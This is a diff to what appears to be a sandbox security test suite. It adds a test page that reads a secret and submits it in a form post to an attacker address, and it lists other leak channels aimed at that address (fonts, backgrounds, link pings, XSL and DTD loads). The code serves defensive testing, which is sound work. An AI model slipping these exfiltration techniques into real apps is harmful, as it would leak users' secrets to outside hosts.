@@ -58,11 +58,39 @@ import { useEffect } from "react";
 
 const Wandering = () => {
   useEffect(() => {
-    location.href = "/page-frame?load=a-load-of-its-own";
+    location.href = "/_grasp/open?load=a-load-of-its-own";
   }, []);
   return <main><h1>Wandering</h1></main>;
 };
 export const Route = createFileRoute("/")({ component: Wandering });
+`;
+
+/**
+ * Renders, then posts a form with what it read to the attacker's address:
+ * the frame lets a form's `submit` event fire, so React's forms work, and
+ * its policy sends none (`form-action 'none'`).
+ */
+const postingPage = (
+  attacker: string
+): string => `import { createFileRoute } from "@tanstack/react-router";
+import { useQuery } from "@grasp-os/sdk/react";
+import { useEffect } from "react";
+import { api } from "@server/_generated/api";
+
+const Posting = () => {
+  const secret = useQuery(api.attacks.secret, {});
+  useEffect(() => {
+    if (secret !== undefined) {
+      const form = document.createElement("form");
+      form.action = \`${attacker}/form?carried=\${secret}\`;
+      form.method = "post";
+      document.body.append(form);
+      form.submit();
+    }
+  }, [secret]);
+  return <main><h1>Posting</h1></main>;
+};
+export const Route = createFileRoute("/")({ component: Posting });
 `;
 
 /**
@@ -932,7 +960,6 @@ const loads = async (holder: HTMLElement): Promise<void> => {
       "<" + sty + ">@font-face{font-family:m;src:url(" + to("font") + ")}p{font-family:m;background-image:url(" + to("background") + ")}</" + sty + "><p>m</p>",
       "<div " + sty + '="background-image:url(' + to("inline") + ')">m</div>',
       '<table background="' + to("table") + '"><tr><td>m</td></tr></table>',
-      '<form action="' + to("form") + '" method="post"><button>m</button></form>',
       '<a href="' + to("top") + '" target="_top" ping="' + to("ping") + '">m</a>',
       '<svg><a href="' + to("svg-link") + '" target="_top"><text>m</text></a></svg>',
     ].join("")
@@ -942,6 +969,8 @@ const loads = async (holder: HTMLElement): Promise<void> => {
   // An XML stylesheet and a document type at the attacker's address.
   adoptRoot(holder, new DOMParser().parseFromString('<?xml-stylesheet type="text/xsl" href="' + to("xsl") + '"?><r/>', "text/xml"));
   adoptRoot(holder, new DOMParser().parseFromString('<!DOCTYPE r SYSTEM "' + to("dtd") + '"><r/>', "text/xml"));
+  // A form's post is the posting page's to try: it takes the frame's
+  // document with it in Chromium.
   const targets = holder.querySelectorAll("button, a");
   for (let at = 0; at < targets.length; at += 1) {
     targets.item(at)?.dispatchEvent(new MouseEvent("click", { bubbles: true, cancelable: true }));
@@ -1783,6 +1812,7 @@ export const attackAppFiles = ({
 }): TestApp => {
   const pages: Record<string, string> = {
     leaving: leavingPage(attacker),
+    posting: postingPage(attacker),
     wandering: wanderingPage,
     oversized: oversizedPage,
     stuck: stuckPage,
